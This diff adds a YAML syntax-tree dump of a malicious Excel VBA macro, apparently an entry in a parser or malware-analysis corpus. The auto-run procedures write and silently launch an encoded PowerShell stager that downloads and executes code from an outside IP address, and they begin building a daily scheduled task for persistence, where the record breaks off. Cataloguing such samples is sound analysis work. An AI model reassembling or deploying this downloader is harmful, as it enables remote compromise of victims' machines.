@@ -1,0 +1,5467 @@
+case: 2d731e41f45a339c98ade66b22f3412ba5c02b52a190b71f3347bcd12ca1e4e2
+modules:
+- path: scripts/2d731e41f45a339c98ade66b22f3412ba5c02b52a190b71f3347bcd12ca1e4e2/Module1.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Module1"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 6
+        name: Auto_Open
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 3
+          kind:
+            type: call
+            callee:
+              source: Debugging
+              kind:
+                type: identifier
+                name: Debugging
+            args: []
+            explicit_call: false
+        - line: 4
+          kind:
+            type: call
+            callee:
+              source: Persist
+              kind:
+                type: identifier
+                name: Persist
+            args: []
+            explicit_call: false
+        - line: 5
+          kind:
+            type: call
+            callee:
+              source: XML
+              kind:
+                type: identifier
+                name: XML
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 8
+        end_line: 12
+        name: Workbook_Open
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 9
+          kind:
+            type: call
+            callee:
+              source: Debugging
+              kind:
+                type: identifier
+                name: Debugging
+            args: []
+            explicit_call: false
+        - line: 10
+          kind:
+            type: call
+            callee:
+              source: Persist
+              kind:
+                type: identifier
+                name: Persist
+            args: []
+            explicit_call: false
+        - line: 11
+          kind:
+            type: call
+            callee:
+              source: XML
+              kind:
+                type: identifier
+                name: XML
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 15
+        end_line: 61
+        name: Debugging
+        kind: function
+        visibility: public
+        is_static: false
+        parameters: []
+        return_type: Variant
+        body:
+        - line: 16
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Str
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 17
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: fso
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+        - line: 18
+          kind:
+            type: assignment
+            target:
+              source: fso
+              kind:
+                type: identifier
+                name: fso
+            value:
+              source: CreateObject("Scripting.FileSystemObject")
+              kind:
+                type: call
+                callee:
+                  source: CreateObject
+                  kind:
+                    type: identifier
+                    name: CreateObject
+                args:
+                - name: null
+                  value:
+                    source: '"Scripting.FileSystemObject"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: Scripting.FileSystemObject
+            set: true
+            explicit_let: false
+        - line: 19
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Fileout
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+        - line: 20
+          kind:
+            type: assignment
+            target:
+              source: Fileout
+              kind:
+                type: identifier
+                name: Fileout
+            value:
+              source: fso.CreateTextFile("C:\Users\Public\UL.ps1", True, True)
+              kind:
+                type: call
+                callee:
+                  source: fso.CreateTextFile
+                  kind:
+                    type: member
+                    target:
+                      source: fso
+                      kind:
+                        type: identifier
+                        name: fso
+                    member: CreateTextFile
+                args:
+                - name: null
+                  value:
+                    source: '"C:\Users\Public\UL.ps1"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: C:\Users\Public\UL.ps1
+                - name: null
+                  value:
+                    source: 'True'
+                    kind:
+                      type: literal
+                      literal: boolean
+                      value: 'True'
+                - name: null
+                  value:
+                    source: 'True'
+                    kind:
+                      type: literal
+                      literal: boolean
+                      value: 'True'
+            set: true
+            explicit_let: false
+        - line: 23
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: '"powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3"'
+              kind:
+                type: literal
+                literal: string
+                value: powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3
+            set: false
+            explicit_let: false
+        - line: 24
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE
+            set: false
+            explicit_let: false
+        - line: 25
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A
+            set: false
+            explicit_let: false
+        - line: 26
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw
+            set: false
+            explicit_let: false
+        - line: 27
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU
+            set: false
+            explicit_let: false
+        - line: 28
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD
+            set: false
+            explicit_let: false
+        - line: 29
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A
+            set: false
+            explicit_let: false
+        - line: 30
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ
+            set: false
+            explicit_let: false
+        - line: 31
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5
+            set: false
+            explicit_let: false
+        - line: 32
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF
+            set: false
+            explicit_let: false
+        - line: 33
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA
+            set: false
+            explicit_let: false
+        - line: 34
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg
+            set: false
+            explicit_let: false
+        - line: 35
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN
+            set: false
+            explicit_let: false
+        - line: 36
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE
+            set: false
+            explicit_let: false
+        - line: 37
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA
+            set: false
+            explicit_let: false
+        - line: 38
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA
+            set: false
+            explicit_let: false
+        - line: 39
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8
+            set: false
+            explicit_let: false
+        - line: 40
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG
+            set: false
+            explicit_let: false
+        - line: 41
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A
+            set: false
+            explicit_let: false
+        - line: 42
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw
+            set: false
+            explicit_let: false
+        - line: 43
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu
+            set: false
+            explicit_let: false
+        - line: 44
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC
+            set: false
+            explicit_let: false
+        - line: 45
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA
+            set: false
+            explicit_let: false
+        - line: 46
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA
+            set: false
+            explicit_let: false
+        - line: 47
+          kind:
+            type: assignment
+            target:
+              source: Str
+              kind:
+                type: identifier
+                name: Str
+            value:
+              source: Str + "AoACQAYgAtAGoATwBJAG4AJwAnACkA"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: Str
+                  kind:
+                    type: identifier
+                    name: Str
+                right:
+                  source: '"AoACQAYgAtAGoATwBJAG4AJwAnACkA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: AoACQAYgAtAGoATwBJAG4AJwAnACkA
+            set: false
+            explicit_let: false
+        - line: 49
+          kind:
+            type: call
+            callee:
+              source: Fileout.Write
+              kind:
+                type: member
+                target:
+                  source: Fileout
+                  kind:
+                    type: identifier
+                    name: Fileout
+                member: Write
+            args:
+            - source: Str
+              kind:
+                type: identifier
+                name: Str
+            explicit_call: false
+        - line: 50
+          kind:
+            type: call
+            callee:
+              source: Fileout.Close
+              kind:
+                type: member
+                target:
+                  source: Fileout
+                  kind:
+                    type: identifier
+                    name: Fileout
+                member: Close
+            args: []
+            explicit_call: false
+        - line: 52
+          kind:
+            type: assignment
+            target:
+              source: strComputer
+              kind:
+                type: identifier
+                name: strComputer
+            value:
+              source: '"."'
+              kind:
+                type: literal
+                literal: string
+                value: .
+            set: false
+            explicit_let: false
+        - line: 53
+          kind:
+            type: declaration
+            visibility: default
+            keyword: const
+            declarators:
+            - name: HIDDEN_WINDOW
+              dimensions: null
+              with_events: false
+              new: false
+              typ: null
+              value:
+                source: '0'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '0'
+        - line: 55
+          kind:
+            type: assignment
+            target:
+              source: objWMIService
+              kind:
+                type: identifier
+                name: objWMIService
+            value:
+              source: GetObject("winmgmts:\\" & strComputer & "\root\cimv2")
+              kind:
+                type: call
+                callee:
+                  source: GetObject
+                  kind:
+                    type: identifier
+                    name: GetObject
+                args:
+                - name: null
+                  value:
+                    source: '"winmgmts:\\" & strComputer & "\root\cimv2"'
+                    kind:
+                      type: binary
+                      operator: '&'
+                      left:
+                        source: '"winmgmts:\\" & strComputer'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"winmgmts:\\"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: winmgmts:\\
+                          right:
+                            source: strComputer
+                            kind:
+                              type: identifier
+                              name: strComputer
+                      right:
+                        source: '"\root\cimv2"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: \root\cimv2
+            set: true
+            explicit_let: false
+        - line: 56
+          kind:
+            type: assignment
+            target:
+              source: objStartup
+              kind:
+                type: identifier
+                name: objStartup
+            value:
+              source: objWMIService.Get("Win32_ProcessStartup")
+              kind:
+                type: call
+                callee:
+                  source: objWMIService.Get
+                  kind:
+                    type: member
+                    target:
+                      source: objWMIService
+                      kind:
+                        type: identifier
+                        name: objWMIService
+                    member: Get
+                args:
+                - name: null
+                  value:
+                    source: '"Win32_ProcessStartup"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: Win32_ProcessStartup
+            set: true
+            explicit_let: false
+        - line: 57
+          kind:
+            type: assignment
+            target:
+              source: objConfig
+              kind:
+                type: identifier
+                name: objConfig
+            value:
+              source: objStartup.SpawnInstance_
+              kind:
+                type: member
+                target:
+                  source: objStartup
+                  kind:
+                    type: identifier
+                    name: objStartup
+                member: SpawnInstance_
+            set: true
+            explicit_let: false
+        - line: 58
+          kind:
+            type: assignment
+            target:
+              source: objConfig.ShowWindow
+              kind:
+                type: member
+                target:
+                  source: objConfig
+                  kind:
+                    type: identifier
+                    name: objConfig
+                member: ShowWindow
+            value:
+              source: HIDDEN_WINDOW
+              kind:
+                type: identifier
+                name: HIDDEN_WINDOW
+            set: false
+            explicit_let: false
+        - line: 59
+          kind:
+            type: assignment
+            target:
+              source: objProcess
+              kind:
+                type: identifier
+                name: objProcess
+            value:
+              source: GetObject("winmgmts:\\" & strComputer & "\root\cimv2:Win32_Process")
+              kind:
+                type: call
+                callee:
+                  source: GetObject
+                  kind:
+                    type: identifier
+                    name: GetObject
+                args:
+                - name: null
+                  value:
+                    source: '"winmgmts:\\" & strComputer & "\root\cimv2:Win32_Process"'
+                    kind:
+                      type: binary
+                      operator: '&'
+                      left:
+                        source: '"winmgmts:\\" & strComputer'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"winmgmts:\\"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: winmgmts:\\
+                          right:
+                            source: strComputer
+                            kind:
+                              type: identifier
+                              name: strComputer
+                      right:
+                        source: '"\root\cimv2:Win32_Process"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: \root\cimv2:Win32_Process
+            set: true
+            explicit_let: false
+        - line: 60
+          kind:
+            type: call
+            callee:
+              source: objProcess.Create
+              kind:
+                type: member
+                target:
+                  source: objProcess
+                  kind:
+                    type: identifier
+                    name: objProcess
+                member: Create
+            args:
+            - source: Str
+              kind:
+                type: identifier
+                name: Str
+            - source: 'Null'
+              kind:
+                type: literal
+                literal: 'null'
+                value: 'Null'
+            - source: objConfig
+              kind:
+                type: identifier
+                name: objConfig
+            - source: intProcessID
+              kind:
+                type: identifier
+                name: intProcessID
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 62
+        end_line: 121
+        name: XML
+        kind: function
+        visibility: public
+        is_static: false
+        parameters: []
+        return_type: Variant
+        body:
+        - line: 63
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: St
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 64
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: '"<?xml version=''1.0'' encoding=''UTF-16''?>"'
+              kind:
+                type: literal
+                literal: string
+                value: <?xml version='1.0' encoding='UTF-16'?>
+            set: false
+            explicit_let: false
+        - line: 65
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "<Task version='1.2' xmlns='http://schemas.microsoft.com/windows/2004/02/mit/task'>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"<Task version=''1.2'' xmlns=''http://schemas.microsoft.com/windows/2004/02/mit/task''>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: <Task version='1.2' xmlns='http://schemas.microsoft.com/windows/2004/02/mit/task'>
+            set: false
+            explicit_let: false
+        - line: 66
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  <RegistrationInfo>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  <RegistrationInfo>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  <RegistrationInfo>'
+            set: false
+            explicit_let: false
+        - line: 67
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Date>2016-06-14T10:22:08</Date>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Date>2016-06-14T10:22:08</Date>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Date>2016-06-14T10:22:08</Date>'
+            set: false
+            explicit_let: false
+        - line: 68
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Author>UL</Author>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Author>UL</Author>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Author>UL</Author>'
+            set: false
+            explicit_let: false
+        - line: 69
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + " </RegistrationInfo>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '" </RegistrationInfo>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ' </RegistrationInfo>'
+            set: false
+            explicit_let: false
+        - line: 70
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  <Triggers>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  <Triggers>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  <Triggers>'
+            set: false
+            explicit_let: false
+        - line: 71
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "   <CalendarTrigger>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"   <CalendarTrigger>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '   <CalendarTrigger>'
+            set: false
+            explicit_let: false
+        - line: 72
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "       <StartBoundary>2016-06-21T11:00:00</StartBoundary>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"       <StartBoundary>2016-06-21T11:00:00</StartBoundary>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '       <StartBoundary>2016-06-21T11:00:00</StartBoundary>'
+            set: false
+            explicit_let: false
+        - line: 73
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "       <Enabled>true</Enabled>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"       <Enabled>true</Enabled>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '       <Enabled>true</Enabled>'
+            set: false
+            explicit_let: false
+        - line: 74
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <ScheduleByDay>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <ScheduleByDay>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <ScheduleByDay>'
+            set: false
+            explicit_let: false
+        - line: 75
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "        <DaysInterval>1</DaysInterval>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"        <DaysInterval>1</DaysInterval>"'
+                  kind:
+                    type: literal
+                    literal: string
